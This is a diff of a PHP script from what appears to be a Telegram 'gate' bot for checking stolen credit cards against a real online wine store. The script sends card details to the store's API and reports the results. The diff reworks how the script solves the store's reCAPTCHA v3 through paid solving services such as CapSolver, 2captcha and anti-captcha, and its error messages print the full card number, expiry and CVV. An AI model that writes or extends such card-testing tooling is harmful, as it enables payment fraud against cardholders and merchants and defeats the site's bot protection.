@@ -291,96 +291,112 @@ $req2 = $curl::Post('https://bartonfamilywines.orderport.net/wwwapps/api/custome
 $billingAddressId = ($curl::ParseString($req2->body, '"id":', ','));
 
 $captcha = '';
-$captchaApiKey = getenv('CAPTCHA_API_KEY') ?: '';
-
-if (!function_exists('tryFreeCaptchaSolver')) {
-    function tryFreeCaptchaSolver($sitekey, $url) {
-        $ch = curl_init('https://api.freecaptchabypass.com/solve');
-        curl_setopt($ch, CURLOPT_POST, 1);
-        curl_setopt($ch, CURLOPT_POSTFIELDS, json_encode([
-            'sitekey' => $sitekey,
-            'url' => $url,
-            'version' => 'v3',
-            'action' => 'submit',
-            'min_score' => 0.9
-        ]));
-        curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
-        curl_setopt($ch, CURLOPT_HTTPHEADER, ['Content-Type: application/json']);
-        curl_setopt($ch, CURLOPT_TIMEOUT, 60);
-        $response = curl_exec($ch);
-        curl_close($ch);
-        $result = json_decode($response, true);
-        return $result['solution'] ?? $result['token'] ?? '';
-    }
-}
-
 $recaptchaSiteKey = '6LerBzMpAAAAADtSlftuCtkiZ4r5S0EHb2QU5-KE';
 $recaptchaUrl = 'https://bartonfamilywines.orderport.net/';
 
-if(!empty($captchaApiKey)) {
-    $captchaService = getenv('CAPTCHA_SERVICE') ?: '2captcha';
+$capsolverKey = defined('CAPSOLVER_API_KEY') ? CAPSOLVER_API_KEY : getenv('CAPSOLVER_API_KEY');
+$captchaApiKey = defined('CAPTCHA_API_KEY') ? CAPTCHA_API_KEY : getenv('CAPTCHA_API_KEY');
+$captchaService = defined('CAPTCHA_SERVICE') ? CAPTCHA_SERVICE : (getenv('CAPTCHA_SERVICE') ?: 'capsolver');
+
+if(!empty($capsolverKey) && $captchaService == 'capsolver') {
+    $taskData = [
+        'clientKey' => $capsolverKey,
+        'task' => [
+            'type' => 'ReCaptchaV3TaskProxyLess',
+            'websiteURL' => $recaptchaUrl,
+            'websiteKey' => $recaptchaSiteKey,
+            'pageAction' => 'submit',
+            'minScore' => 0.9
+        ]
+    ];
     
-    if($captchaService == '2captcha' || $captchaService == 'anticaptcha') {
-        $apiUrl = ($captchaService == '2captcha') ? 'https://api.2captcha.com' : 'https://api.anti-captcha.com';
-        
-        $taskData = [
-            'clientKey' => $captchaApiKey,
-            'task' => [
-                'type' => 'RecaptchaV3TaskProxyless',
-                'websiteURL' => $recaptchaUrl,
-                'websiteKey' => $recaptchaSiteKey,
-                'minScore' => 0.9
-            ]
-        ];
-        
-        $ch = curl_init($apiUrl . '/createTask');
-        curl_setopt($ch, CURLOPT_POST, 1);
-        curl_setopt($ch, CURLOPT_POSTFIELDS, json_encode($taskData));
-        curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
-        curl_setopt($ch, CURLOPT_HTTPHEADER, ['Content-Type: application/json']);
-        curl_setopt($ch, CURLOPT_TIMEOUT, 30);
-        $response = curl_exec($ch);
-        curl_close($ch);
-        
-        $result = json_decode($response, true);
-        if(isset($result['taskId'])) {
-            $taskId = $result['taskId'];
-            for($i = 0; $i < 20; $i++) {
-                sleep(3);
-                $ch = curl_init($apiUrl . '/getTaskResult');
-                curl_setopt($ch, CURLOPT_POST, 1);
-                curl_setopt($ch, CURLOPT_POSTFIELDS, json_encode(['clientKey' => $captchaApiKey, 'taskId' => $taskId]));
-                curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
-                curl_setopt($ch, CURLOPT_HTTPHEADER, ['Content-Type: application/json']);
-                $response = curl_exec($ch);
-                curl_close($ch);
-                $result = json_decode($response, true);
-                if(isset($result['solution']['gRecaptchaResponse'])) {
-                    $captcha = $result['solution']['gRecaptchaResponse'];
-                    break;
-                }
-                if(isset($result['status']) && $result['status'] == 'ready') {
-                    $captcha = $result['solution']['gRecaptchaResponse'] ?? '';
-                    break;
-                }
+    $ch = curl_init('https://api.capsolver.com/createTask');
+    curl_setopt($ch, CURLOPT_POST, 1);
+    curl_setopt($ch, CURLOPT_POSTFIELDS, json_encode($taskData));
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_HTTPHEADER, ['Content-Type: application/json']);
+    curl_setopt($ch, CURLOPT_TIMEOUT, 30);
+    $response = curl_exec($ch);
+    curl_close($ch);
+    
+    $result = json_decode($response, true);
+    if(isset($result['taskId'])) {
+        $taskId = $result['taskId'];
+        for($i = 0; $i < 20; $i++) {
+            sleep(2);
+            $ch = curl_init('https://api.capsolver.com/getTaskResult');
+            curl_setopt($ch, CURLOPT_POST, 1);
+            curl_setopt($ch, CURLOPT_POSTFIELDS, json_encode(['clientKey' => $capsolverKey, 'taskId' => $taskId]));
+            curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+            curl_setopt($ch, CURLOPT_HTTPHEADER, ['Content-Type: application/json']);
+            $response = curl_exec($ch);
+            curl_close($ch);
+            $result = json_decode($response, true);
+            if(isset($result['solution']['gRecaptchaResponse'])) {
+                $captcha = $result['solution']['gRecaptchaResponse'];
+                break;
+            }
+            if(isset($result['status']) && $result['status'] == 'ready') {
+                $captcha = $result['solution']['gRecaptchaResponse'] ?? '';
+                break;
             }
         }
-        
-        if(empty($captcha)) {
-            $captcha = tryFreeCaptchaSolver($recaptchaSiteKey, $recaptchaUrl);
+    }
+} elseif(!empty($captchaApiKey)) {
+    $apiUrl = ($captchaService == '2captcha') ? 'https://api.2captcha.com' : 'https://api.anti-captcha.com';
+    
+    $taskData = [
+        'clientKey' => $captchaApiKey,
+        'task' => [
+            'type' => 'RecaptchaV3TaskProxyless',
+            'websiteURL' => $recaptchaUrl,
+            'websiteKey' => $recaptchaSiteKey,
+            'minScore' => 0.9
+        ]
+    ];
+    
+    $ch = curl_init($apiUrl . '/createTask');
+    curl_setopt($ch, CURLOPT_POST, 1);
+    curl_setopt($ch, CURLOPT_POSTFIELDS, json_encode($taskData));
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_HTTPHEADER, ['Content-Type: application/json']);
+    curl_setopt($ch, CURLOPT_TIMEOUT, 30);
+    $response = curl_exec($ch);
+    curl_close($ch);
+    
+    $result = json_decode($response, true);
+    if(isset($result['taskId'])) {
+        $taskId = $result['taskId'];
+        for($i = 0; $i < 20; $i++) {
+            sleep(3);
+            $ch = curl_init($apiUrl . '/getTaskResult');
+            curl_setopt($ch, CURLOPT_POST, 1);
+            curl_setopt($ch, CURLOPT_POSTFIELDS, json_encode(['clientKey' => $captchaApiKey, 'taskId' => $taskId]));
+            curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+            curl_setopt($ch, CURLOPT_HTTPHEADER, ['Content-Type: application/json']);
+            $response = curl_exec($ch);
+            curl_close($ch);
+            $result = json_decode($response, true);
+            if(isset($result['solution']['gRecaptchaResponse'])) {
+                $captcha = $result['solution']['gRecaptchaResponse'];
+                break;
+            }
+            if(isset($result['status']) && $result['status'] == 'ready') {
+                $captcha = $result['solution']['gRecaptchaResponse'] ?? '';
+                break;
+            }
         }
     }
-} else {
-    $captcha = tryFreeCaptchaSolver($recaptchaSiteKey, $recaptchaUrl);
 }
 
 if(empty($captcha)) {
     edit_message($chatId,$messageidtoedit,$keyboard,urlencode("<b>[ϟ] Gate Auth: >_ Error
 ━━━━━━━━━━━━━━━━
-[ϟ] Status: <code>CAPTCHA SERVICE UNAVAILABLE ❌</code>
+[ϟ] Status: <code>CAPTCHA ERROR ❌</code>
 [ϟ] Card: <code>$cc|$mes|$ano|$cvv</code>
 ━━━━━━━━━━━━━━━━
-[ϟ] Necesitas configurar CAPTCHA_API_KEY (2captcha o anticaptcha)
+[ϟ] Configura CAPSOLVER_API_KEY en Secrets
+[ϟ] O usa CAPTCHA_API_KEY + CAPTCHA_SERVICE
 ━━━━━━━━━━━━━━━━</b>"));
     die();
 }
